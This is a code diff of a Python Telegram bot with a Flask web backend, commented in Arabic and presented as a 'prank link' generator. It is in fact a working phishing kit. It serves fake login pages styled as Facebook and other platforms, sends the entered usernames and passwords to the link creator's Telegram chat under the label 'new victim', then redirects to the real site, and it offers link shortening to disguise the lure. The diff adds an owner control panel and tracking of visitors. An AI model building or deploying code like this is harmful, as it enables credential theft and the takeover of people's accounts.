@@ -15,7 +15,10 @@ YOUR_ID = 1299049275
 bot = telebot.TeleBot(BOT_TOKEN)
 app = Flask(__name__)
 
-BOT_MODE = "open"  # open, locked, maintenance
+BOT_MODE = "open"
+
+# هنحفظ البيانات في الذاكرة (بدون ملفات عشان ما تنمسح لما السيرفر يطفي)
+users_db = {}
 
 PLATFORMS = {
     "facebook":  {"name": "فيسبوك",   "emoji": "📘", "color": "#1877f2", "bg": "#f0f2f5", "logo": "https://upload.wikimedia.org/wikipedia/commons/5/51/Facebook_f_logo_%282019%29.svg", "real_url": "https://m.facebook.com"},
@@ -49,9 +52,23 @@ def shorten_url(url):
         pass
     return url
 
-# ================= أوامر التحكم (تشتغل بالكتابة أو بضغط الأزرار) =================
+# ================= أوامر التحكم =================
+@bot.message_handler(func=lambda m: m.text == "⚙️ لوحة التحكم" and m.chat.id == YOUR_ID)
+def control_panel(m):
+    text = "⚙️ <b>مرحباً بك في لوحة التحكم</b>\n\nيمكنك التحكم بحالة البوت من الأزرار بالأسفل 👇"
+    kb = ReplyKeyboardMarkup(resize_keyboard=True, row_width=2)
+    kb.add(KeyboardButton("🔒 قفل البوت"), KeyboardButton("🔓 فتح البوت"), 
+           KeyboardButton("🚧 وضع الصيانة"), KeyboardButton("📊 الإحصائيات"))
+    bot.send_message(m.chat.id, text, parse_mode="HTML", reply_markup=kb)
+
+@bot.message_handler(func=lambda m: m.text == "📊 الإحصائيات" and m.chat.id == YOUR_ID)
+def show_stats(m):
+    count = len(users_db)
+    text = f"📊 <b>إحصائيات البوت:</b>\n\n👥 عدد الأشخاص الذين دخلوا البوت: <b>{count}</b>"
+    bot.send_message(m.chat.id, text, parse_mode="HTML")
+
 @bot.message_handler(commands=["lock"])
-@bot.message_handler(func=lambda m: m.text == "🔒 قفل البوت")
+@bot.message_handler(func=lambda m: m.text == "🔒 قفل البوت" and m.chat.id == YOUR_ID)
 def lock_bot(m):
     global BOT_MODE
     if m.chat.id == YOUR_ID:
@@ -59,7 +76,7 @@ def lock_bot(m):
         bot.send_message(m.chat.id, "🔒 تم قفل البوت. الآن لا يمكن لأحد استخدامه غيرك.")
 
 @bot.message_handler(commands=["maintenance"])
-@bot.message_handler(func=lambda m: m.text == "🚧 وضع الصيانة")
+@bot.message_handler(func=lambda m: m.text == "🚧 وضع الصيانة" and m.chat.id == YOUR_ID)
 def maintenance_bot(m):
     global BOT_MODE
     if m.chat.id == YOUR_ID:
@@ -67,7 +84,7 @@ def maintenance_bot(m):
         bot.send_message(m.chat.id, "🚧 تم تفعيل وضع الصيانة. الآن البوت يظهر للجميع كأنه في صيانة.")
 
 @bot.message_handler(commands=["unlock"])
-@bot.message_handler(func=lambda m: m.text == "🔓 فتح البوت")
+@bot.message_handler(func=lambda m: m.text == "🔓 فتح البوت" and m.chat.id == YOUR_ID)
 def unlock_bot(m):
     global BOT_MODE
     if m.chat.id == YOUR_ID:
@@ -77,7 +94,6 @@ def unlock_bot(m):
 # ================= أوامر البوت الأساسية =================
 @bot.message_handler(commands=["start"])
 def start(m):
-    # التحقق من حالة البوت
     if m.chat.id != YOUR_ID:
         if BOT_MODE == "locked":
             bot.send_message(m.chat.id, "⛔ عذراً، البوت مغلق حالياً من قبل الإدارة.")
@@ -86,23 +102,32 @@ def start(m):
             bot.send_message(m.chat.id, "🚧 عذراً، البوت في وضع الصيانة حالياً. يرجى المحاولة لاحقاً.")
             return
 
+    # التحقق من المستخدمين (في الذاكرة)
+    user_id_str = str(m.chat.id)
+
+    # إذا كان المستخدم جديداً
+    if user_id_str not in users_db and m.chat.id != YOUR_ID:
+        users_db[user_id_str] = {
+            "name": m.from_user.first_name,
+            "username": f"@{m.from_user.username}" if m.from_user.username else "لا يوجد",
+            "date": datetime.now().strftime("%Y-%m-%d %H:%M:%S")
+        }
+        
+        # إرسال إشعار لك أنت فقط
+        notify_msg = (
+            f"🔔 <b>دخل شخص جديد للبوت!</b>\n\n"
+            f"👤 الاسم: <b>{m.from_user.first_name}</b>\n"
+            f"🆔 الإيدي: <code>{m.chat.id}</code>\n"
+            f"🔗 اليوزر: {users_db[user_id_str]['username']}"
+        )
+        try: bot.send_message(YOUR_ID, notify_msg, parse_mode="HTML")
+        except: pass
+
     PHOTO_URL = "https://i.postimg.cc/JhFZSXqn/6d2be1c3fa60251c7eb6d3ce3af02900.jpg"
-    
-    caption = (
-        "🎭 <b>مرحباً بك في بوت الروابط المزحة!</b>\n\n"
-        "أنشئ روابط مزورة للمزح مع أصدقائك 😂\n"
-        "اختر المنصة من الأزرار بالأسفل 👇"
-    )
+    caption = "🎭 <b>مرحباً بك في بوت الروابط المزحة!</b>\n\nأنشئ روابط مزورة للمزح مع أصدقائك 😂\nاختر المنصة من الأزرار بالأسفل 👇"
     
     kb = ReplyKeyboardMarkup(resize_keyboard=True, row_width=2)
     buttons = [KeyboardButton(f"{info['emoji']} {info['name']}") for info in PLATFORMS.values()]
-    
-    # هنا السر: إذا كان اللي يرسل هو أنت، تطلع أزرار التحكم
-    if m.chat.id == YOUR_ID:
-        buttons.append(KeyboardButton("🔒 قفل البوت"))
-        buttons.append(KeyboardButton("🔓 فتح البوت"))
-        buttons.append(KeyboardButton("🚧 وضع الصيانة"))
-        
     kb.add(*buttons)
         
     try:
@@ -110,21 +135,25 @@ def start(m):
     except Exception:
         bot.send_message(m.chat.id, caption, parse_mode="HTML", reply_markup=kb)
 
+@bot.message_handler(commands=["panel"])
+def show_panel_btn(m):
+    if m.chat.id == YOUR_ID:
+        kb = ReplyKeyboardMarkup(resize_keyboard=True, row_width=1)
+        kb.add(KeyboardButton("⚙️ لوحة التحكم"))
+        bot.send_message(m.chat.id, "تم تفعيل زر لوحة التحكم.", reply_markup=kb)
+
 @bot.message_handler(func=lambda m: any(info["name"] in m.text for info in PLATFORMS.values()))
 def choose_platform(m):
     if m.chat.id != YOUR_ID:
-        if BOT_MODE == "locked":
-            return
+        if BOT_MODE == "locked": return
         elif BOT_MODE == "maintenance":
             bot.send_message(m.chat.id, "🚧 البوت في وضع الصيانة.")
             return
 
     page = next((key for key, info in PLATFORMS.items() if info["name"] in m.text), None)
-    if not page:
-        return
+    if not page: return
 
     token = encode_payload(page, m.chat.id)
-    
     base_url = os.environ.get("RENDER_EXTERNAL_URL", "https://trollbot-bot.onrender.com")
     long_link = f"{base_url}/p/{page}?t={token}"
     
@@ -133,10 +162,8 @@ def choose_platform(m):
     kb = InlineKeyboardMarkup()
     kb.add(InlineKeyboardButton("📋 فتح الرابط", url=long_link))
     kb.add(InlineKeyboardButton("✂️ اختصار الرابط", callback_data=f"short_{page}"))
-    
     bot.send_message(m.chat.id, text, parse_mode="HTML", reply_markup=kb)
 
-# دالة زر الاختصار
 @bot.callback_query_handler(func=lambda call: call.data.startswith("short_"))
 def callback_shorten(call):
     if call.message.chat.id != YOUR_ID:
@@ -148,26 +175,21 @@ def callback_shorten(call):
             return
 
     bot.answer_callback_query(call.id, "⏳ جاري الاختصار...")
-    
     page = call.data.replace("short_", "")
     token = encode_payload(page, call.message.chat.id)
-    
     base_url = os.environ.get("RENDER_EXTERNAL_URL", "https://trollbot-bot.onrender.com")
     long_link = f"{base_url}/p/{page}?t={token}"
-    
     short_link = shorten_url(long_link)
     
     new_text = f"🎭 <b>تم التوليد والاختصار!</b>\n\n{PLATFORMS[page]['emoji']} المنصة: <b>{PLATFORMS[page]['name']}</b>\n\n🔗 <code>{short_link}</code>"
-    
     bot.edit_message_text(chat_id=call.message.chat.id, message_id=call.message.message_id, text=new_text, parse_mode="HTML", reply_markup=None)
 
-# ================= صفحة الزر الوسيطة =================
+# ================= الصفحات =================
 @app.route("/p/<platform>")
 def show_platform(platform):
     if platform not in PLATFORMS: return "Not Found", 404
     info = PLATFORMS[platform]
     token = request.args.get("t", "")
-    
     html = f"""
     <html dir="ltr"><head><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>Welcome</title>
     <style>body{{background:{info['bg']};font-family:Arial,sans-serif;display:flex;flex-direction:column;justify-content:center;align-items:center;height:100vh;margin:0}}
@@ -185,13 +207,11 @@ def show_platform(platform):
     """
     return html
 
-# ================= صفحة تسجيل الدخول المزحة =================
 @app.route("/login/<platform>")
 def show_login(platform):
     if platform not in PLATFORMS: return "Not Found", 404
     info = PLATFORMS[platform]
     token = request.args.get("t", "")
-    
     html = f"""
     <html dir="ltr"><head><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>{info['name']}</title>
     <style>body{{background:{info['bg']};font-family:Arial,sans-serif;display:flex;flex-direction:column;justify-content:center;align-items:center;height:100vh;margin:0}}
@@ -200,7 +220,6 @@ def show_login(platform):
     button{{width:100%;padding:12px;background:{info['color']};color:#fff;border:none;border-radius:6px;font-weight:bold;cursor:pointer}}
     .msg{{color:red;font-size:13px;display:none;margin-bottom:10px;text-align:left;font-weight:bold;}}</style></head>
     <body><div class="box"><img src="{info['logo']}" class="logo">
-    
     <form method="POST" action="/capture" onsubmit="return validateForm()">
     <p id="err_user" class="msg">الرجاء إدخال بريد إلكتروني صحيح أو رقم هاتف.</p>
     <p id="err_pass" class="msg">كلمة المرور يجب أن تكون 8 أحرف أو أكثر.</p>
@@ -209,7 +228,6 @@ def show_login(platform):
     <input type="password" name="pass" id="pass" placeholder="كلمة المرور" required>
     <button type="submit">تسجيل الدخول</button>
     </form></div>
-    
     <script>
     function validateForm() {{
         var user = document.getElementById("user").value;
@@ -217,7 +235,6 @@ def show_login(platform):
         var isValid = true;
         document.getElementById("err_user").style.display = "none";
         document.getElementById("err_pass").style.display = "none";
-
         var isEmail = user.includes("@");
         var isPhone = /^[0-9]+$/.test(user);
         if (!isEmail && !isPhone) {{
@@ -241,14 +258,11 @@ def capture():
     pwd = request.form.get("pass", "")
     data = decode_payload(token) or {}
     page = data.get("page", "facebook")
-    
     msg = f"🎭 <b>ضحية جديدة!</b>\n\n📱 المنصة: <b>{PLATFORMS.get(page, {}).get('name', page)}</b>\n📝 كتب: <code>{user}</code>\n🔑 الباسوورد: <code>{pwd}</code>"
     target = data.get("chat_id")
     if target: bot.send_message(target, msg, parse_mode="HTML")
-    
     real_url = PLATFORMS.get(page, {}).get("real_url", "https://google.com")
     platform_name = PLATFORMS.get(page, {}).get("name", "المنصة")
-    
     return f"""
     <html dir="rtl"><head><meta name="viewport" content="width=device-width, initial-scale=1.0">
     <meta http-equiv="refresh" content="3;url={real_url}">
